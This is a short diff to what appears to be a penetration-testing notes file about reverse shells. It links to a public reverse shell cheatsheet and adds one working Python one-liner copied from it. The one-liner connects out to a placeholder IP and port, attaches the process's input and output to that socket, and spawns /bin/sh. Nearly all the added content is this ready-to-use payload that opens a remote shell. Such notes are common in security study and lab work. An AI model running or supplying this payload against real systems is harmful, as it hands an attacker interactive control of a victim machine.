@@ -30,7 +30,12 @@ Super awesome Github repo with a bunch of different reverse shells:
 https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md  
 
 
+An example of a ipv4 Python reverse shell from that repo:  
 
+```python
+python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{IP}",{PORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
+
+```
 
 
 
